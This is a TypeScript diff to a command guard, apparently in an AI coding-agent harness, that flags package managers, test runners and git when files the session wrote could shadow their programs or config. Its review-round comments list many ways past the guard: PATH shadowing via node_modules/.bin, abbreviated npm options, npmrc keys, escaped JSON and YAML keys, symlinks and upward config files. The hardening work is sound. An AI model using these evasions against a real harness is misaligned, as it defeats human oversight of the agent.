+    // (Project review 7, round 102, Opus: npm, pnpm and yarn put every node_modules/.bin from the
+    // project up to / in front of the PATH their scripts run with: a `sh` or `node` there runs in
+    // place of the real one, and a write there may shadow any word of a script.)
+    // (Round 103, Sol: and from the directory `--prefix`, `-C`, `--dir`, `--cwd` select, or every
+    // package's with a workspace option; Opus: any node_modules/.bin outside the project, whatever
+    // it holds, and any write with a node_modules in its path (a rename into place); bun too.)
+    if (/^(npm|pnpm|yarn|bun)$/.test(name)) {
+      const cwd = ctx.cwdOf?.(cmd);
+      const root = ctx.scope?.root;
+      const starts: (string | undefined)[] = [cwd];
+      // (Round 138, Neon: long words as npm reads them, `--no-workspace=sub`, `--Prefix=sub`,
+      // `--no-no-workspaces`.)
+      const fa = args.map(npmFolded);
+      // (Round 139, Opus: nopt takes a unique prefix, `--prefi=sub`: a long word that only begins one
+      // of the options this walk reads is a directory the check cannot place.)
+      // (Round 142, Opus: pnpm's `--parallel` is `--recursive` with more; `--sequential` read alike.)
+      // (Round 143, Opus: and `--filter-prod`, `--filter-pro=a`.)
+      // (Round 161, Neon: and pnpm's `--workspace-root`.)
+      const WALKED = ["--prefix", "--dir", "--cwd", "--workspace", "--workspaces", "--workspace-root", "--filter", "--filter-prod", "--recursive", "--parallel", "--sequential"];
+      if (fa.some((a) => abbreviates(a, WALKED) && !WALKED.includes(a.split("=")[0]))) starts.push(undefined);
+      // (Round 140, Opus: nopt reads a long spelling of a shorthand as the shorthand, `--ws` for
+      // `--workspaces`: a long word of three letters or fewer is one the check cannot place.)
+      const faOwn = fa.indexOf("--") < 0 ? fa : fa.slice(0, fa.indexOf("--"));
+      if (faOwn.some((a) => /^--[^=]{1,3}(=|$)/.test(a) && !/^--(dir|cwd|all|dev)(=|$)/.test(a))) starts.push(undefined);
+      // (Round 141, Opus: and a word of any length whose letters are all shorthands, `--sssC sub` for
+      // `--prefix sub`, `--sssw sub`: a long word of shorthand letters only, as written (nopt keeps
+      // the case here), holding one that moves the manager (npm's C and w, pnpm's C, F, r and w),
+      // other than the options the walk reads by name.)
+      const rawOwn = args.indexOf("--") < 0 ? args : args.slice(0, args.indexOf("--"));
+      // (npm 11's single-letter shorthands; pnpm's adds F and r. yarn and bun do not read this way.)
+      const letters = name === "pnpm" ? /^--[?BCDEHLOPSacdfghlmnpqsvwyFr]+$/ : /^--[?BCDEHLOPSacdfghlmnpqsvwy]+$/;
+      const moving = name === "pnpm" ? /[CFrw]/ : /[Cw]/;
+      if ((name === "npm" || name === "pnpm") && rawOwn.some((a) => { const n = a.split("=")[0]; return letters.test(n) && moving.test(n) && !/^--(prefix|dir|cwd|workspace|workspaces|filter|recursive)$/.test(n); })) starts.push(undefined);
+      for (const [k, a] of fa.entries()) {
+        const m = /^(--prefix|-C|--dir|--cwd)(=(.*))?$/.exec(a) ?? (/^-C./.test(a) ? [a, "-C", "=", a.slice(2)] : null);
+        if (!m) continue;
+        const v = m[2] ? m[3] : fa[k + 1];
+        // (Round 159, Neon: `~` is the home directory, which bash or npm expands: one starting with
+        // `~` is a directory the check cannot place.)
+        starts.push(v === undefined || /[$`]|^~/.test(v) || cwd === undefined ? undefined : path.resolve(cwd, v));
+      }
+      for (const [k, a] of fa.entries()) {
+        const m = /^(-w|--workspace)(=(.*))?$/.exec(a);
+        const v = m ? (m[2] ? m[3] : fa[k + 1]) : undefined;
+        if (v !== undefined && /^~/.test(v)) starts.push(undefined);
+        else if (v !== undefined && cwd !== undefined && !/[$`]/.test(v) && v.includes("/")) starts.push(path.resolve(cwd, v));
+      }
+      // (Round 151, Opus: npm enters workspace mode from its config too, `.npmrc` `workspaces=true`,
+      // `npm_config_workspaces`: a workspace key in any npmrc from a start directory up to `/` or
+      // the user's, or in the environment, starts the walk; one the check cannot read does too.)
+      const configWorkspaces = (): boolean => {
+        // (Round 153, Sol, Opus: an npmrc or the environment may name another npmrc, `userconfig=`,
+        // `globalconfig=`: such a key starts the walk too. `prefix=` moves the global one to
+        // `<prefix>/etc/npmrc`, which is read in turn; a prefix the check cannot place starts it.)
+        const named = (k: string) => /workspace|userconfig|globalconfig|\$/i.test(k.replace(/_/g, "-"));
+        const prefixes: string[] = [];
+        // (Round 154, Opus, Sol: npm cuts a value at `;` or `#` and reads a relative prefix from where
+        // it runs, and a prefix may name itself: only an absolute (or `~/`) prefix of plain
+        // characters is placed, and each is read once; any other starts the walk.)
+        const prefixAt = (value: string, _base: string) => {
+          // (Round 156, Opus: npm expands `~/` only; a bare `~` is a directory named `~` where it runs.)
+          // (Round 157, Opus: `~//abs` is `/abs` to npm, which resolves the rest from home: a `~/` whose
+          // rest is absolute is not placed.)
+          if (!/^(\/|~\/(?!\/))[A-Za-z0-9_@./~-]*$/.test(value)) return false;
+          const at = path.resolve(value.replace(/^~(?=\/)/, os.homedir()));
+          if (!prefixes.includes(at)) prefixes.push(at);
+          return true;
+        };
+        for (const [n, v] of Object.entries(process.env)) if (/^npm_config_/i.test(n) && v && named(n.slice(11))) return true;
+        for (const [n, v] of Object.entries(process.env)) if (/^npm_config_prefix$/i.test(n) && v && !prefixAt(v, cwd ?? os.homedir())) return true;
+        // (Round 155, Sol, Opus: npm's global prefix is `PREFIX` where it is set, and `DESTDIR` goes in
+        // front of the default one: `PREFIX` is placed as a prefix is, and a `DESTDIR` starts the walk.)
+        if (process.env.PREFIX && !prefixAt(process.env.PREFIX, cwd ?? os.homedir())) return true;
+        if (process.env.DESTDIR) return true;
+        if (ctx.allAssigned && [...ctx.allAssigned.keys()].some((n) => /^npm_config_/i.test(n) && named(n.slice(11)))) return true;
+        if (cmd.argv.some((w) => /^npm_config_[^=]*workspace/i.test(w))) return true;
+        // (Round 154, Sol, Opus: a command-line prefix moves the global npmrc to `<prefix>/etc/npmrc`:
+        // it is read for every start directory, and one the check cannot place starts the walk.)
+        if (starts.some((st) => st === undefined)) return true;
+        for (const st of starts) if (st !== undefined) prefixes.push(path.resolve(st));
+        const files = new Set<string>();
+        for (const st of starts) for (let d = st, k = 0; d !== undefined && k < 64; k++) {
+          files.add(path.join(d, ".npmrc"));
+          const up = path.dirname(d);
+          if (up === d) break;
+          d = up;
+        }
+        files.add(path.join(os.homedir(), ".npmrc"));
+        files.add(path.resolve(path.dirname(process.execPath), "..", "etc", "npmrc"));
+        // (Round 154, Opus: inside opencode the running program is not the node npm runs under: the
+        // global npmrc beside each node on the PATH is read too.)
+        for (const dir of (process.env.PATH ?? "").split(":")) {
+          if (!dir.startsWith("/")) continue;
+          try {
+            const node = fs.realpathSync(path.join(dir, "node"));
+            files.add(path.resolve(path.dirname(node), "..", "etc", "npmrc"));
+          } catch {
+            // No node there.
+          }
+          // (Round 155, Opus: and npm's builtin config, `npmrc` in its own package directory.)
+          try {
+            const npm = fs.realpathSync(path.join(dir, "npm"));
+            files.add(path.resolve(path.dirname(npm), "..", "npmrc"));
+          } catch {
+            // No npm there.
+          }
+        }
+        for (const [n, v] of Object.entries(process.env)) if (/^npm_config_userconfig$/i.test(n) && v) files.add(path.resolve(cwd ?? os.homedir(), v));
+        // (Round 152, Sol, Opus: a key with no `=` is set to true, `workspaces`, and a quoted key
+        // decodes its escapes, `"work\u0073paces"=true`: read by npmrcKeys, which npx's check
+        // uses; a line it cannot read as npm does sends the walk on too.)
+        const readOne = (f: string): boolean => {
+          const keys = npmrcKeys(f);
+          if (typeof keys === "string" || keys?.some(named)) return true;
+          if (keys?.some((k) => /^prefix$/i.test(k.replace(/_/g, "-")))) {
+            let text = "";
+            try {
+              text = fs.readFileSync(f, "utf8");
+            } catch {
+              return true;
+            }
+            const lines = [...text.matchAll(/^\s*prefix\s*=\s*(.*?)\s*$/gim)];
+            // (Round 159, Neon: a `prefix` key with no `prefix=` line, `prefix[]=`, is not placed.)
+            if (!lines.length) return true;
+            for (const m of lines) if (!prefixAt(m[1], path.dirname(f))) return true;
+          }
+          return false;
+        };
+        for (const f of files) if (readOne(f)) return true;
+        for (let k = 0; k < prefixes.length; k++) {
+          if (k > 16) return true;
+          if (readOne(path.join(prefixes[k], "etc", "npmrc"))) return true;
+        }
+        return false;
+      };
+      if (root && (fa.some((a) => /^(-w|--workspace|--workspaces|--workspace-root|-ws|--filter|--filter-prod|-F|-r|--recursive|--parallel|--sequential|workspace|workspaces)(=|$)/.test(a)) || (name === "npm" && configWorkspaces()))) {
+        // (Round 104, Sol: a walk cut short leaves packages unread: the decider's.)
+        let budget = 2000;
+        const linked = new Set<string>();
+        const walk = (d: string, depth: number) => {
+          if (depth > 8 || --budget < 0) {
+            starts.push(undefined);
+            return;
+          }
+          let entries: fs.Dirent[] = [];
+          try {
+            entries = fs.readdirSync(d, { withFileTypes: true });
+          } catch {
+            return;
+          }
+          // (Round 143, Opus: a workspace package may be a link to a directory elsewhere, which the
+          // workspace globs follow: the walk starts at the directory it leads to as well.)
+          // (Round 144, Opus: and the link may be the packages' parent, `packages -> ~/x/pkgs`: the
+          // walk goes on into the directory a link outside the project leads to, within the same
+          // budget, each such directory once.)
+          for (const e of entries) if (e.isSymbolicLink() && e.name !== "node_modules" && e.name !== ".git") {
+            try {
+              const real = fs.realpathSync(path.join(d, e.name));
+              if (!fs.statSync(real).isDirectory() || linked.has(real)) continue;
+              // (Round 145, Opus: one in the project starts the walk too, `packages/a ->
+              // ../node_modules/foo`; under a node_modules or .git, which the walk does not enter, it
+              // is a directory the check cannot place.)
+              if (root !== undefined && (real === root || real.startsWith(root + "/"))) {
+                starts.push(real);
+                if (/\/(node_modules|\.git)(\/|$)/.test(real.slice(root.length))) starts.push(undefined);
+                continue;
+              }
+              linked.add(real);
+              starts.push(real);
+              walk(real, depth + 1);
+            } catch {
+              // A dangling link names no package.
+            }
+          }
+          for (const e of entries) if (e.isDirectory() && e.name !== "node_modules" && e.name !== ".git") {
+            starts.push(path.join(d, e.name));
+            walk(path.join(d, e.name), depth + 1);
+          }
+        };
+        // (Round 146, Sol, Opus: a workspace list may name directories outside the project,
+        // `"workspaces": ["../sib"]`, which no walk of the project reaches.)
+        // (Round 147, Sol, Opus: a brace hides the `..`, `{..,.}/sib`, and npm and pnpm read the list
+        // nearest where they run, `app/package.json`: every list from each start directory up to `/`
+        // is read, and an entry passes only as a plain relative pattern (a leading `!` excludes);
+        // anything else, or a list the check cannot read, is a directory it cannot place.)
+        const plain = (e: unknown) => typeof e === "string" && /^!?[A-Za-z0-9_@.\/*-]+$/.test(e) && !e.includes("..") && !/^!?\//.test(e);
+        // (Round 148, Opus: a list in a directory above the project names directories outside it,
+        // `mono/package.json` with `packages/*` and `npm test -w sib`: any list outside the project
+        // is one the check cannot place, whatever it holds.)
+        const outsideRoot = (dir: string) => !(dir === root || dir.startsWith(root + "/"));
+        const listsOk = (dir: string): boolean => {
+          try {
+            const pj = path.join(dir, "package.json");
+            if (fs.existsSync(pj)) {
+              // (Round 159, Neon: a FIFO would hold the read: only a regular file is read.)
+              if (!fs.statSync(pj).isFile()) return false;
+              const text = fs.readFileSync(pj, "utf8");
+              // (Round 149, Opus: a parser that keeps the first of two keys reads another list.)
+              // (Round 150, Sol: in any spelling, `"workspac\u0065s"`: every key is decoded.)
+              // (Round 159, Neon: and `"packages"` in the object form, `{"packages":[..],"packages":[..]}`.)
+              let named = 0;
+              let packages = 0;
+              for (const m of text.matchAll(/"((?:[^"\\]|\\.)*)"\s*:/g)) {
+                try {
+                  const key = JSON.parse(`"${m[1]}"`);
+                  if (key === "workspaces") named++;
+                  if (key === "packages") packages++;
+                } catch {
+                  return false;
+                }
+              }
+              if (named > 1 || packages > 1) return false;
+              const ws = (JSON.parse(text) as { workspaces?: unknown }).workspaces;
+              if (ws !== undefined && outsideRoot(dir)) return false;
+              const list = Array.isArray(ws) ? ws : ws && typeof ws === "object" ? (ws as { packages?: unknown }).packages ?? [] : ws === undefined ? [] : null;
+              if (!Array.isArray(list) || !list.every(plain)) return false;
+            }
+            const py = path.join(dir, "pnpm-workspace.yaml");
+            if (fs.existsSync(py)) {
+              if (outsideRoot(dir) || !fs.statSync(py).isFile()) return false;
+              // (Round 150, Opus: YAML breaks a line at a lone CR, `name: x\rpackages:\r  - ../sib`:
+              // past CRLF, any character but a tab, LF or printable ASCII is the decider's.)
+              const raw = fs.readFileSync(py, "utf8").replace(/\r\n/g, "\n");
+              if (/[^\t\n\x20-\x7e]/.test(raw)) return false;
+              const lines = raw.split("\n");
+              // (Round 148, Sol, Opus: only a file of the plain structure is read: every top-level
+              // line a plain key, the first content at column 0, no document markers or directives.
+              // An indented root mapping or a quoted, escaped, tagged or merged key is the decider's.)
+              const content = lines.filter((l) => !/^\s*(#.*)?$/.test(l));
+              if (content.length && /^\s/.test(content[0])) return false;
+              if (content.some((l) => /^\S/.test(l) && !/^[A-Za-z_][\w-]*\s*:(\s|$)/.test(l))) return false;
+              // (Round 149, Opus: an anchor and an alias, `x: &a ../sib` and `- *a`: an unquoted item
+              // starting with `*` or `&`, or an anchor anywhere, is the decider's.)
+              if (content.some((l) => /(^|[\s:\-[{,])&[^\s]/.test(l) || /^\s+-\s+[*&]/.test(l))) return false;
+              if (lines.filter((l) => /^["']?packages["']?\s*:/.test(l)).length > 1) return false;
+              let inPackages = false;
+              for (const l of lines) {
+                if (/^\S/.test(l) && !/^#/.test(l)) {
+                  inPackages = /^packages\s*:/.test(l);
+                  if (inPackages && !/^packages\s*:\s*(#.*)?$/.test(l)) return false;
+                  continue;
+                }
+                if (!inPackages || /^\s*(#.*)?$/.test(l)) continue;
+                // (Round 150, Opus: a `#` starts a comment only after a blank, `- packages/*#/../x`.)
+                const m = /^\s+-\s+(['"]?)([^'"\s]+)\1(\s+#.*)?\s*$/.exec(l);
+                if (!m || !plain(m[2])) return false;
+              }
+            }
+            return true;
+          } catch {
+            return false;
+          }
+        };
+        const listed = new Set<string>();
+        for (const st of [...starts, root]) {
+          if (st === undefined) continue;
+          for (let dir = st, k = 0; k < 64; k++) {
+            if (!listed.has(dir)) {
+              listed.add(dir);
+              if (!listsOk(dir)) {
+                starts.push(undefined);
+                break;
+              }
+            }
+            const up = path.dirname(dir);
+            if (up === dir) break;
+            dir = up;
+          }
+        }
+        walk(root, 0);
+      }
+      const inProject = (p: string) => root !== undefined && (p === root || p.startsWith(root + "/"));
+      let shadow: string | undefined;
+      for (const start of starts) {
+        if (start === undefined) {
+          shadow ??= "a directory the check cannot place";
+          continue;
+        }
+        let dir = start;
+        for (let k = 0; k < 64 && !shadow; k++) {
+          const bin = path.join(dir, "node_modules", ".bin");
+          if (!inProject(dir) && fs.existsSync(bin)) shadow = bin;
+          else for (const b of ["sh", "node"]) {
+            try {
+              fs.accessSync(fs.realpathSync(path.join(bin, b)), fs.constants.X_OK);
+              shadow = path.join(bin, b);
+            } catch {
+              // Not there, or not a program the PATH search would run.
+            }
+          }
+          const up = path.dirname(dir);
+          if (up === dir) break;
+          dir = up;
+        }
+      }
+      const wroteBin = [...written].find((p) => /(^|\/)node_modules(\/|$)/.test(p));
+      if (shadow || wroteBin) add({ action: "classify", reason: `${name} runs its scripts with ${shadow ?? wroteBin} in front of the PATH` });
+    }
+    // (Round 98, Opus: vitest's `--environment h` is vitest-environment-h.)
+    if (name === "vitest" && args.some((a, i) => /^--environment(=|$)/.test(a) && !/^(node|jsdom|happy-dom|edge-runtime)$/.test(a.includes("=") ? a.slice(a.indexOf("=") + 1) : args[i + 1] ?? ""))) add({ action: "classify", reason: "vitest loads an environment package it names by prefix" });
+    if (jsRunner && args.some((a) => /^--(rootDir|root-dir|roots|root|dir)(=|$)/.test(a) || (name === "vitest" && /^-r/.test(a)))) add({ action: "classify", reason: `${name} with another root directory, where the files it names are looked up` });
+    if (pyTest || isPytestCall(name, args)) {
+      // (Round 129, Sol: `pythonpath` in any spelling, `-qo pythonpath=src`, `-qopythonpath=src`.)
+      const moved = ctx.allAssigned?.has("PYTHONPATH") || cmd.argv.some((w) => /^PYTHONPATH=/.test(w)) || process.env.PYTHONPATH !== undefined || args.some((a) => /pythonpath/i.test(a));
+      // (Round 127, Neon: `-p` in a cluster, `-qp h`, `-qph`.)
+      const named = args.some((a, i) => {
+        if (a.startsWith("--") || !/^-[A-Za-z]*p/.test(a)) return false;
+        const rest = a.slice(a.indexOf("p") + 1).replace(/^=/, "");
+        return !/^no:/.test(rest || (args[i + 1] ?? ""));
+      });
+      if (args.includes("--pyargs") || (moved && named)) add({ action: "classify", reason: `${name} imports a module by name from a search path the check does not read` });
+    }
+    // (Project review 7, round 91, Opus: an option's file attached with `=`, `vitest --config=v.ts`,
+    // `jest --setupFiles=./h.js`, `mocha --require=./h.js`, `bun test --preload=./h.js`, is read for
+    // a change time as the spaced spelling is.)
+    if (FILE_RUNNERS.has(name) || jsRunner || pyTest) {
+      for (const a of dashes < 0 ? args : args.slice(0, dashes)) {
+        // (Round 100, Opus: a dotted option, `--coverage.customProviderModule=./p.js`, too.)
+        const m = /^--?[\w.-]+=(.+)$/s.exec(a);
+        if (m) {
+          for (const v of m[1].split(",")) if (v) moduleRuns(v);
+        }
+        // (Round 92, Sol, Opus: a short option's file attached with no `=`, `mocha -r./h.js`; round
+        // 93: inside a cluster, `mocha -br./h.js`, `jest -ic./h.js`: every tail of the word.)
+        if (/^-[A-Za-z]./s.test(a)) for (let k = 2; k < a.length; k++) moduleRuns(a.slice(k).replace(/^=/, ""));
+      }
+    }
     if (INTERPRETERS.has(name) || /^python3?(\.\d+)?$/.test(name)) {
       // -m/-c/-e execute a module or inline code, not their next operand as a script path.
       if (!args.some((a) => /^(-m|-c|-e|--eval|--print)$/.test(a))) {
@@ -8034,7 +8755,7 @@ export function argvGuard(cmd: Simple, ctx: ArgvContext): GuardVerdict | undefin
         places.push(p === undefined ? undefined : path.dirname(p));
       }
     }
-    add(runnerTouched(name, places, wrote, marks, ctx, note, anywhere));
+    add(runnerTouched(name, places, wrote, marks, ctx, note, anywhere, !word.includes("/")));
   }
   return verdict;
 }
@@ -8344,7 +9065,10 @@ function safeAfterWrite(name: string, args: string[], cmd: Simple, ctx: ArgvCont
   // show one, held to those as well.)
   // (Cross-check, Opus: git takes a long option by a prefix, `--v`, `--pat`, `--inter`.)
   const showsDiff = (rest: string[]) => rest.some((w) => /^-[a-zA-Z]*[vpi]/.test(w) || (w.startsWith("--") && w.split("=")[0].length >= 3 && ["--verbose", "--patch", "--interactive"].some((n) => n.startsWith(w.split("=")[0]))));
-  if (FILTER_GIT.has(sub)) return config(showsDiff(call.rest));
+  // (Project review 7, round 35, Neon: under the user's `commit.verbose`, `git commit --dry-run`,
+  // `--long` and a commit through the editor show the diff too: a commit is held to the diff
+  // programs in every form.)
+  if (FILTER_GIT.has(sub)) return config(sub === "commit" || showsDiff(call.rest));
   if (DIFF_GIT.has(sub)) return config(true);
   // `git stash` in every form saves and restores files of the work tree (a smudge filter may
   // run); `list` and `show` print a log or a diff.
@@ -8468,8 +9192,8 @@ function listOptions(name: string, args: string[]): string[] {
     // with `=`, a count or a cluster of the program's known flag letters ends the reading.)
     if (a === "--" && name !== "find") {
       const before = words[i - 1] ?? "";
-      const flags = call ? GIT_DASH_DASH[call.sub ?? ""] : DASH_DASH[name];
-      const ends = !before.startsWith("-") || before === "--" || /^-\d+$/.test(before) || (before.startsWith("--") && before.includes("=")) || (flags !== undefined && /^-[^-]/.test(before) && [...before.slice(1)].every((l) => flags.includes(l)));
+      const flags = call ? (Object.hasOwn(GIT_DASH_DASH, call.sub ?? "") ? GIT_DASH_DASH[call.sub ?? ""] : undefined) : DASH_DASH[name];
+      const ends = !before.startsWith("-") || before === "--" || /^-\d+$/.test(before) || (before.startsWith("--") && before.includes("=")) || longFlagEnds(name, call ? call.sub : undefined, before) || (flags !== undefined && /^-[^-]/.test(before) && [...before.slice(1)].every((l) => flags.includes(l)));
       if (ends) break;
       continue;
     }
@@ -8710,7 +9434,7 @@ const isFile = (p: string) => {
 // lie anywhere (found by PATH, at a path the value gives, in the hooks directory, or run from a
 // file it reads): every write of the session's counts for it, one into a temp directory and a
 // mark there included. B8-3's reach stays as it was for every program's own place.
-function runnerTouched(name: string, places: (string | undefined)[], written: Set<string>, unlisted: string[], ctx: ArgvContext, note?: string, anywhere = false): GuardVerdict | undefined {
+function runnerTouched(name: string, places: (string | undefined)[], written: Set<string>, unlisted: string[], ctx: ArgvContext, note?: string, anywhere = false, bareGit = true): GuardVerdict | undefined {
   if (!written.size && !unlisted.length) return undefined;
   const what = note ? `${name}, ${note},` : name;
   if (places.some((p) => p === undefined)) return { action: "classify", reason: `runs ${what} in a place the check cannot tell, after this session wrote files` };
@@ -8720,11 +9444,117 @@ function runnerTouched(name: string, places: (string | undefined)[], written: Se
   // directory above its place counts.)
   const writableDir = (d: string) => !!ctx.inProject?.(d) || !!ctx.canWrite?.(d) || tempDirs().some((t) => within(d, t));
   // (A project's own runner keeps D3: a write above the project does not count for it.)
-  const above = (w: string) => {
-    const d = path.dirname(w);
-    return d !== "/" && dirs.some((p) => within(p, d) && (!!ctx.inProject?.(d) || (!ctx.inProject?.(p) && writableDir(d))));
+  // (Project review 7, round 104, Opus: but the config a runner reads upward does, `../.cargo/
+  // config.toml`, `../go.work`, `../conftest.py`, `../justfile`, `../eslint.config.js`, written in a
+  // writable directory above the runner's place.)
+  const UPWARD = /^(go\.work(\.sum)?|conftest\.py|pytest\.ini|tox\.ini|setup\.cfg|pyproject\.toml|[Jj]ustfile|\.justfile|eslint\.config\.[cm]?[jt]s|\.eslintrc.*|prettier\.config\.[cm]?[jt]s|\.prettierrc.*|babel\.config\..*|\.babelrc.*|jest\.config\..*|vitest\.config\..*|vite\.config\..*|\.mocharc.*|package\.json|\.npmrc|\.yarnrc.*|Cargo\.toml|rust-toolchain(\.toml)?|GNUmakefile|[Mm]akefile|sitecustomize\.py|usercustomize\.py)$/;
+  const UPWARD_DIR = /^\.(cargo|config|yarn|pnpm)$/;
+  // (Round 105, Sol, Opus: just takes its justfile in any case, pytest `.pytest.ini` and
+  // `pytest.toml`, tox `tox.toml`, flake8 `.flake8`: the names in any case, every dotfile, and every
+  // file of a config kind count; a plain `../notes.txt`, `../x.py`, `../x.mk` keeps D3.)
+  // (Round 106, Opus: pipenv reads a Pipfile upward, go a go.mod; pytest imports a package's
+  // modules by their dotted name from the first directory above with no __init__.py, so a written
+  // `../__init__.py` runs, and in a package root any `../x.py` may shadow an import.)
+  // (Round 107, Opus: for every runner, `make test` or `npm test` may run pytest; and above a
+  // package root a whole package, `../requests/__init__.py`, or a `.pyc`, shadows an import: any
+  // write in or below a writable directory above such a place counts.)
+  const packageRoot = dirs.some((p) => fs.existsSync(path.join(p, "__init__.py")));
+  const upward = (b: string) => UPWARD.test(b) || new RegExp(UPWARD.source, "i").test(b) || /^(pipfile(\.lock)?|go\.(mod|sum)|gemfile(\.lock)?|gems\.(rb|locked))$/i.test(b) || b.startsWith(".") || /\.(toml|ini|cfg|jsonc?|ya?ml|[cm]?js|[cm]?ts|rb)$/i.test(b) || b === "__init__.py";
+  const underAncestor = (w: string) => dirs.some((p) => {
+    for (let h = path.dirname(p); h !== "/" && h !== path.dirname(h); h = path.dirname(h)) {
+      if (ctx.inProject?.(h)) continue;
+      // (Round 110, Opus: the write was allowed, so its place was writable: the ancestor need not be.)
+      if (within(w, h)) return true;
+    }
+    return false;
+  });
+  // (Round 108, Opus: `make test` and `just test` run npm or npx, whose PATH and module search
+  // take every node_modules above: a write with a node_modules in its path above the place counts
+  // for every runner.)
+  // (Round 112, Opus: a link in the project that leads out, `.venv -> /tmp/x`, `node_modules ->
+  // ...`, `scripts -> ../shared`: a write under its real place, however spelled, counts.)
+  let outLinks: string[] | undefined;
+  const linksOut = (): string[] => {
+    if (outLinks) return outLinks;
+    outLinks = [];
+    const root = ctx.scope?.root;
+    if (!root) return outLinks;
+    let budget = 5000;
+    const walk = (d: string, depth: number) => {
+      if (depth > 4 || budget <= 0) return;
+      let entries: fs.Dirent[] = [];
+      try {
+        entries = fs.readdirSync(d, { withFileTypes: true });
+      } catch {
+        return;
+      }
+      for (const e of entries) {
+        if (--budget <= 0) return;
+        const f = path.join(d, e.name);
+        if (e.isSymbolicLink()) {
+          try {
+            const real = fs.realpathSync(f);
+            if (!within(real, physical(root))) outLinks!.push(real);
+          } catch {
+            // A link that leads nowhere.
+          }
+        } else if (e.isDirectory() && e.name !== ".git") walk(f, depth + 1);
+      }
+    };
+    walk(root, 0);
+    return outLinks;
   };
-  const near = (w: string) => anywhere || dirs.some((p) => within(w, p)) || above(w);
+  const above = (w: string) => {
+    if (packageRoot && underAncestor(w)) return true;
+    if (linksOut().some((t) => within(w, t))) return true;
+    if (/(^|\/)node_modules(\/|$)/.test(w) && underAncestor(w)) return true;
+    // (Round 109, Opus: uv takes a `../.venv` above a project with no pyproject, yarn a plugin deep
+    // in `../.yarn/plugins/`: a write at any depth under a dot-directory of a writable directory
+    // above the place counts.)
+    if (dirs.some((p) => {
+      for (let h = path.dirname(p); h !== "/" && h !== path.dirname(h); h = path.dirname(h)) {
+        if (ctx.inProject?.(h)) continue;
+        // (Not a dot-directory the place itself lies in, `~/.cache/x/proj`.)
+        const head = path.relative(h, w).split("/")[0];
+        if (within(w, h) && w !== h && head.startsWith(".") && head !== path.relative(h, p).split("/")[0]) return true;
+        // (Round 110, Sol: a dot-directory there that is a link, `.venv -> env`: the write is
+        // recorded at its real place.)
+        let entries: string[] = [];
+        try {
+          entries = fs.readdirSync(h).filter((e) => e.startsWith(".") || e === "node_modules");
+        } catch {
+          // An ancestor the check cannot list.
+        }
+        for (const e of entries) {
+          try {
+            if (!fs.lstatSync(path.join(h, e)).isSymbolicLink()) continue;
+            const real = fs.realpathSync(path.join(h, e));
+            if (within(w, real) && !within(p, real)) return true;
+          } catch {
+            // A link that leads nowhere.
+          }
+        }
+      }
+      return false;
+    })) return true;
+    const d = path.dirname(w);
+    if (d !== "/" && dirs.some((p) => within(p, d) && (!!ctx.inProject?.(d) || (!ctx.inProject?.(p) && writableDir(d))))) return true;
+    const holders = [upward(path.basename(w)) ? d : undefined, UPWARD_DIR.test(path.basename(d)) ? path.dirname(d) : undefined, UPWARD_DIR.test(path.basename(path.dirname(d))) ? path.dirname(path.dirname(d)) : undefined];
+    return holders.some((holder) => holder !== undefined && holder !== "/" && dirs.some((p) => within(p, holder) && !ctx.inProject?.(holder)));
+  };
+  // (Project review 7, round 113, the maintainer's decision, narrowing D3: links in the project or
+  // above it (`scripts -> /tmp/x`, `../.cargo/config.toml -> ../dots/x`) let a write anywhere reach a
+  // project's runner, and no walk of them is ever whole: for a runner whose place is in a project,
+  // every write of the session outside the projects counts, and every unlisted mark there; a write in
+  // the project keeps its reach as before.)
+  // (Not git: it reads its hooks and config from the repository, not from places a write above
+  // reaches. Not a device or /proc, `tar cf /dev/null`.)
+  // (Round 114, Opus: git found by bash as a bare word only, not a project file `./bin/git`; Sol,
+  // Opus: only the sink devices, not a write in /dev/shm.)
+  // (Round 127, Neon: a runner anywhere, in an allowedPaths directory or a temp one too.)
+  const own = !(name === "git" && bareGit);
+  const outsideProjects = (w: string) => !!ctx.inProject && !ctx.inProject(w) && !/^\/dev\/(null|zero|full|random|urandom|tty|stdin|stdout|stderr|fd\/.*)$/.test(w) && !/^\/proc\/(self|thread-self|\d+)\/fd\//.test(w);
+  const near = (w: string) => anywhere || (own && outsideProjects(w)) || dirs.some((p) => within(w, p)) || above(w);
   const all = [...written];
   const hits = [...all.filter(near), ...all.filter((w) => !near(w) && (ctx.inProject ? ctx.inProject(w) : true))];
   if (hits.length) {
@@ -8732,7 +9562,9 @@ function runnerTouched(name: string, places: (string | undefined)[], written: Se
     const shown = hits.slice(0, 3).map((w) => path.relative(at, w) || path.basename(w));
     return { action: "classify", reason: `runs ${what} after this session wrote ${shown.join(", ")}${hits.length > 3 ? ` and ${hits.length - 3} more` : ""}`, files: hits.slice(0, 3).filter(isFile) };
   }
-  const mark = unlisted.find((m) => anywhere || dirs.some((p) => within(m, p) || within(p, m)));
+  // (Round 108, Sol: an unlisted write, `tar -xf x.tar -C ../.cargo`, may hold any file there: it is
+  // judged as a write of a dotfile in it, and above a package root or in a node_modules as any.)
+  const mark = unlisted.find((m) => anywhere || (own && outsideProjects(m)) || dirs.some((p) => within(m, p) || within(p, m)) || above(path.join(m, ".unlisted")) || above(path.join(m, "unlisted", ".unlisted")));
   if (mark) return { action: "classify", reason: `runs ${what} where this session wrote files the check cannot list (${mark})` };
   return undefined;
 }
@@ -9087,7 +9919,7 @@ const FIND_VALUES = [
   ..."-name -iname -path -ipath -wholename -iwholename -regex -iregex -lname -ilname -type -xtype -maxdepth -mindepth -mtime -mmin -ctime -cmin -atime -amin -used -newer -anewer -cnewer -size -user -group -uid -gid -perm -links -inum -samefile -fstype -context -printf -regextype".split(" "),
   ...[..."aBcm"].flatMap((x) => [..."aBcmt"].map((y) => `-newer${x}${y}`)),
 ];
-const PM: Keyed = { values: ["-w", "--workspace", "--filter", "-F", "-p", "--package", "--bin", "--test", "--example", "--bench", "--features", "--target", "-j", "--jobs", "--profile", "-run", "-bench", "-count", "-timeout", "-tags", "-skip", "-parallel", "-cpu", "-benchtime"], checked: ["--prefix", "--cwd", "--manifest-path", "--config", "--target-dir", ...PM_PROGRAM_OPTIONS, "-toolexec", "-exec", "-vettool", "-ldflags", "--ldflags", "-o", "-C", "-modfile", "-overlay", "-pkgdir", "--toolexec", "--exec", "--vettool"], letters: "CZ", attached: false, subs: 2 };
